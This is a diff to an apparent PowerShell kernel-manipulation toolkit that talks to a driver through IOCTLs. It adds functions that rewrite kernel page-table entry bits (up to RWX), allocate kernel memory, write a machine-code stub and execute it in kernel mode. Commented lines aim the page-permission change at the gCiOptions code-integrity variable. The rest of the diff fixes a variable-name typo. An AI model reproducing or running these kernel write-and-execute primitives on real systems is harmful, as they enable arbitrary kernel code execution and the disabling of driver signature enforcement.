@@ -2029,6 +2029,220 @@ function Resolve-PageTableWalk {
     }
 }
 
+# IOCTL_SET_PAGE_BITS    (0x81D -> 0x222074) | Size: 16 bytes
+enum PageAccess {
+    Read    = 1
+    Write   = 2
+    Execute = 3
+    RWX     = 4
+}
+function Get-PageBits {
+    param(
+        [Parameter(Mandatory = $true)]
+        $Handle,
+
+        [Parameter(Mandatory = $true)]
+        $VA64,
+
+        [int]$ProcessId = 4
+    )
+
+    $Pte = Resolve-PageTableWalk -Handle $Handle -VA64 $VA64 -ProcessId $ProcessId | select -ExpandProperty PTE
+    $uPte = [BitConverter]::ToUInt64([BitConverter]::GetBytes([Int64]$Pte), 0)
+
+    [PSCustomObject]@{
+        Hex      = [string]::Format('0x{0:X16}', $uPte)
+        Present  = (($uPte -band 1L) -ne 0L)
+        Writable = (($uPte -band (1L -shl 1)) -ne 0L)
+        UserMode = (($uPte -band (1L -shl 2)) -ne 0L)
+        PWT      = (($uPte -band (1L -shl 3)) -ne 0L)
+        PCD      = (($uPte -band (1L -shl 4)) -ne 0L)
+        Accessed = (($uPte -band (1L -shl 5)) -ne 0L)
+        Dirty    = (($uPte -band (1L -shl 6)) -ne 0L)
+        PAT      = (($uPte -band (1L -shl 7)) -ne 0L)
+        Global   = (($uPte -band (1L -shl 8)) -ne 0L)
+        NoExec   = (($uPte -band (1L -shl 63)) -ne 0L)
+    }
+}
+function Set-PageBits {
+    param(
+        [Parameter(Mandatory)] 
+		$Handle,
+        [Parameter(Mandatory)] 
+		[Int64] $VA,
+        [Int32] $ProcessId = 4,
+        [Parameter(Mandatory)] 
+		[PageAccess] $Access,
+        [switch] $ThrowOnError
+    )
+
+    if ($ProcessId -eq 0) {
+        throw [System.ArgumentException]::new("ProcessId cannot be 0; pass 4 for System or a target PID.")
+    }
+
+    $ioctl = [UInt32]((0x22 -shl 16) -bor (0x81D -shl 2))
+    $size  = 16
+    $ptr   = Set-IntPtr -Size $size -TypeSize ([UInt32], [UInt32], [UInt64]) -Values ($ProcessId, [UInt32]$Access, $VA)
+
+    try {
+        Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode $ioctl -InOutPtr $ptr -InputSize $size -OutputSize 0
+    }
+    catch {
+        if ($ThrowOnError) { throw }
+        return [PsCustomObject]@{
+          Success  = $False
+          NTSTATUS = -1
+          BytesRet = -1
+        }
+    }
+    finally {
+        if ($ptr -ne [IntPtr]::Zero) { [System.Runtime.InteropServices.Marshal]::FreeHGlobal($ptr) }
+    }
+}
+function Test-PageBits {
+    [CmdletBinding()]
+    param(
+        [Parameter(Mandatory)]
+        [IntPtr]$Handle,
+
+        [Int32]$ReturnValue = 0x1337BEEF,
+
+        [string]$PoolTag = 'tstK',
+
+        [UInt32]$ProcessId = 4,
+
+        [ValidateSet('Independent', 'PoolOrIndependent')]
+        [string]$AllocMode = 'Independent',
+
+        [switch]$FlushKernelTb,      # Flushes $allocAddr (not $userVA) if KeFlushSingleTb resolves
+        [switch]$Execute,            # Verifies Alloc -> Walk -> Set-PageBits(RW) -> Write -> Readback
+        [switch]$RestoreBeforeFree   # Opt-in for lab builds where free tolerates PTE edits
+    )
+
+    Assert-KernelHandle -Handle $Handle
+
+    # x64 stub: mov eax, imm32; ret
+    $immBytes = [BitConverter]::GetBytes([Int32]$ReturnValue)
+    $stub     = [byte[]](@(0xB8) + $immBytes + @(0xC3))
+
+    $allocAddr = 0L
+    $allocKind = 'None' # None | Independent | Pool
+    $walk      = $null
+
+    $ntMod = Get-KernelModuleInfo -Handle $Handle -ModuleName 'ntoskrnl.exe'
+
+    try {
+        # 1. Allocate 4KB-capable independent page first
+        $allocRva = Resolve-SymbolRva -FunctionName 'MmAllocateIndependentPages'
+        if ($ntMod -and [Int64]$ntMod.ImageBase -ne 0L -and $allocRva -and [Int64]$allocRva -ne 0L) {
+            $allocFn   = [Int64]$ntMod.ImageBase + [Int64]$allocRva
+            $allocRes  = Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $allocFn -Args @([UInt64]0x1000, [UInt32]::MaxValue, [UInt64]0, [UInt32]0)
+            $candidate = [Int64]$allocRes.ReturnValue
+            if ($candidate -ne 0L) {
+                $allocAddr = $candidate
+                $allocKind = 'Independent'
+            }
+        }
+
+        # Optional fallback to pool only if requested
+        if ($allocAddr -eq 0L -and $AllocMode -eq 'PoolOrIndependent') {
+            $alloc = New-KernelPoolAlloc -Handle $Handle -Size 0x1000 -PoolTag $PoolTag
+            if (-not $alloc.Status.Success -or $alloc.KernelAddress -eq 0L) {
+                throw "New-KernelPoolAlloc failed (NTSTATUS $($alloc.Status.NTSTATUS))."
+            }
+            $allocAddr = [Int64]$alloc.KernelAddress
+            $allocKind = 'Pool'
+        }
+
+        if ($allocAddr -eq 0L) {
+            throw "Failed to allocate a kernel VA via MmAllocateIndependentPages."
+        }
+
+        # 2. Confirm 4KB page-table walk before touching PTE bits
+        $walk = Resolve-PageTableWalk -Handle $Handle -VA64 $allocAddr -ProcessId $ProcessId
+        $isLargePde = (($walk.PDE -band 0x80L) -ne 0L)
+        if ($null -eq $walk -or $walk.FailedLevel -or $walk.PageSize -ne '4KB' -or $walk.Pde -eq 0 -or $isLargePde) {
+            throw ("VA 0x{0:X16} not eligible for 4KB PTE edit (FailedLevel={1}, PageSize={2}, PDE=0x{3:X16})." -f `
+                $allocAddr, $walk.FailedLevel, $walk.PageSize, $walk.Pde)
+        }
+
+        # 3. RW -> write stub -> optional kernel TLB flush -> readback check
+        $ret = Set-PageBits -Handle $Handle -ProcessId $ProcessId -VA $allocAddr -Access ([PageAccess]::Write) -ThrowOnError
+        if ($ret.Status -eq $false) {
+            throw
+        }
+        [void](Write-KernelVaMemory -Handle $Handle -TargetVA $allocAddr -Bytes $stub)
+
+        if ($FlushKernelTb -and $ntMod -and [Int64]$ntMod.ImageBase -ne 0L) {
+            $flushRva = Resolve-SymbolRva -FunctionName 'KeFlushSingleTb'
+            if ($flushRva -and [Int64]$flushRva -ne 0L) {
+                [void](Invoke-KernelFunctionAtVa `
+                    -Handle $Handle `
+                    -FunctionVA ([Int64]$ntMod.ImageBase + [Int64]$flushRva) `
+                    -Args @([UInt64]$allocAddr))
+            }
+        }
+
+        $readBack = Invoke-VARead -Handle $Handle -VA $allocAddr -BlockSize $stub.Length
+        $bytesMatch = ($null -ne $readBack) -and ($readBack.Length -eq $stub.Length)
+        if ($bytesMatch) {
+            for ($i = 0; $i -lt $stub.Length; $i++) {
+                if ($readBack[$i] -ne $stub[$i]) { $bytesMatch = $false; break }
+            }
+        }
+
+        if (-not $bytesMatch) {
+            throw "Stub readback mismatch at 0x$($allocAddr.ToString('X16'))."
+        }
+
+        if ($Execute) {
+            
+            # 4. RX -> invoke stub
+            $ret = Set-PageBits -Handle $Handle -ProcessId $ProcessId -VA ($allocAddr) -Access ([PageAccess]::Execute) -ThrowOnError
+            if ($ret.Status -eq $false) {
+                throw
+            }
+
+            $callRes = Invoke-KernelFunctionAtVa -Handle $Handle -FunctionVA $allocAddr -Args @()
+            $ret32   = [BitConverter]::ToInt32([BitConverter]::GetBytes([Int64]($callRes.ReturnValue -band 0xFFFFFFFF)), 0)
+
+            return [PSCustomObject]@{
+                Stage          = 'Executed'
+                AllocKind      = $allocKind
+                StubVA         = ('0x{0:X16}' -f $allocAddr)
+                PteBeforeWalk  = ('0x{0:X16}' -f $walk.Pte)
+                ExpectedInt32  = $ReturnValue
+                RawReturnValue = ('0x{0:X16}' -f $callRes.ReturnValue)
+                ActualInt32    = $ret32
+                Matched        = ($ret32 -eq $ReturnValue)
+                Status         = $callRes.Status
+            }
+        }
+
+        return [PSCustomObject]@{
+            Stage         = 'WriteAndVerifyOnly'
+            AllocKind     = $allocKind
+            StubVA        = ('0x{0:X16}' -f $allocAddr)
+            PteBeforeWalk = ('0x{0:X16}' -f $walk.Pte)
+            BytesVerified = $true
+            ExpectedInt32 = $ReturnValue
+            ActualInt32   = $null
+            Matched       = $null
+        }
+    }
+    finally {
+        if ($allocAddr -ne 0L) {
+            if ($RestoreBeforeFree) {
+                [void](Set-PageBits -Handle $Handle -ProcessId $ProcessId -VA ([UInt64]$allocAddr) -Access ([PageAccess]::Write))
+            }
+            if ($allocKind -eq 'Pool') {
+                [void](Free-KernelPoolAlloc -Handle $Handle -KernelAddress $allocAddr -PoolTag $PoolTag)
+            }
+            # Independent pages are intentionally left alone unless you add your build's free RVA.
+        }
+    }
+}
+
 # IOCTL_CPUID (0x817 -> 0x22205C) | Size: 24 bytes
 function Invoke-Cpuid {
     param(
@@ -4124,24 +4338,24 @@ function Resolve-KTimerDpcPtr {
         [Parameter(Mandatory)][Int64]$NtBase
     )
 
-    if ($nLl -eq $script:WaitKeysInitialized) {
+    if ($null -eq $script:WaitKeysInitialized) {
         $script:WaitKeysInitialized = $true
         [UInt64]$script:CachedWaitAlways = 0L
         [UInt64]$script:CachedWaitNever  = 0L
 
         $syms = Resolve-SymbolRva -FunctionName @('KiWaitAlways', 'KiWaitNever')
-        if ($nLl -ne $syms -and $syms['KiWaitAlways'] -gt 0) {
+        if ($null -ne $syms -and $syms['KiWaitAlways'] -gt 0) {
             $b = Read-KernelSafe -Handle $Handle -VA ($NtBase + $syms['KiWaitAlways']) -Size 8
-            if ($nLl -ne $b) {
+            if ($null -ne $b) {
                 [byte[]]$waArr = @($b) | ForEach-Object { [byte]$_ }
                 if ($waArr.Length -ge 8) {
                     $script:CachedWaitAlways = [BitConverter]::ToUInt64($waArr, 0)
                 }
             }
         }
-        if ($nLl -ne $syms -and $syms['KiWaitNever'] -gt 0) {
+        if ($null -ne $syms -and $syms['KiWaitNever'] -gt 0) {
             $b = Read-KernelSafe -Handle $Handle -VA ($NtBase + $syms['KiWaitNever']) -Size 8
-            if ($nLl -ne $b) {
+            if ($null -ne $b) {
                 [byte[]]$wnArr = @($b) | ForEach-Object { [byte]$_ }
                 if ($wnArr.Length -ge 8) {
                     $script:CachedWaitNever = [BitConverter]::ToUInt64($wnArr, 0)
@@ -4302,7 +4516,7 @@ function Enum-KernelTimer {
     if ($Cancel) {
         # Resolve KeCancelTimer via PDB symbol
         $keCancelRva = Resolve-SymbolRva -FunctionName KeCancelTimer
-        if ($nLl -eq $keCancelRva -or $keCancelRva -le 0) {
+        if ($null -eq $keCancelRva -or $keCancelRva -le 0) {
             Write-Error "PDB symbol 'KeCancelTimer' not found."
             return
         }
@@ -4323,7 +4537,7 @@ function Enum-KernelTimer {
 
     # Resolve both symbols in one call via PDB
     $symbols = Resolve-SymbolRva -FunctionName @('KiProcessorBlock','KeNumberProcessors')
-    if ($nLl -eq $symbols -or $nLl -eq $symbols['KiProcessorBlock'] -or $nLl -eq $symbols['KeNumberProcessors']) {
+    if ($null -eq $symbols -or $null -eq $symbols['KiProcessorBlock'] -or $null -eq $symbols['KeNumberProcessors']) {
         Write-Error "PDB symbol resolution failed for KiProcessorBlock / KeNumberProcessors."
         return
     }
@@ -4332,7 +4546,7 @@ function Enum-KernelTimer {
 
     # Read processor count (KeNumberProcessors is a CCHAR / byte)
     $numProcBytes = Read-KernelSafe -Handle $Handle -VA $keNumProcVA -Size 4
-    if ($nLl -eq $numProcBytes) {
+    if ($null -eq $numProcBytes) {
         Write-Error "Failed to read KeNumberProcessors."
         return
     }
@@ -4378,7 +4592,7 @@ function Enum-KernelTimer {
 
                 # Read the fLl KTIMER struct (64 bytes)
                 $timerBytes = Read-KernelSafe -Handle $Handle -VA $timerVA -Size 64
-                if ($nLl -eq $timerBytes) { break }
+                if ($null -eq $timerBytes) { break }
 
                 # Extract KTIMER fields
                 $dueTime     = [BitConverter]::ToInt64($timerBytes, $KTIMER_DueTime)
@@ -4398,7 +4612,7 @@ function Enum-KernelTimer {
 
                 if ($dpcPtr -ne 0) {
                     $dpcBytes = Read-KernelSafe -Handle $Handle -VA $dpcPtr -Size 64
-                    if ($nLl -ne $dpcBytes) {
+                    if ($null -ne $dpcBytes) {
                         $deferredRoutine = [BitConverter]::ToInt64($dpcBytes, $KDPC_DeferredRoutine)
                         $deferredContext = [BitConverter]::ToInt64($dpcBytes, $KDPC_DeferredContext)
                         $dpcModuleName   = Resolve-VaToModule -VA $deferredRoutine -Modules $ModuleList
@@ -7826,6 +8040,12 @@ try {
 
     $ntMod  = Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe'
     $ntBase = [Int64]$ntMod.ImageBase
+
+    # Page Set / Info
+    #$TargetVA = [Int64](Get-gCiOptionsAddress)
+    #Test-PageBits -Handle $hFile -Execute
+    #Set-PageBits  -Handle $hFile -VA $TargetVA -ProcessId 4 -Access ([PageAccess]::RWX)
+    #Get-PageBits  -Handle $hFile -VA64 $TargetVA -ProcessId 4 | Format-List
 
     #Resolve-SsdtTable -Handle $hFile -Table SSDT |
     #    Format-Table -Property Index,RVA,PDB,FunctionVA,StackParams,Module,Name,Base,Sub -AutoSize
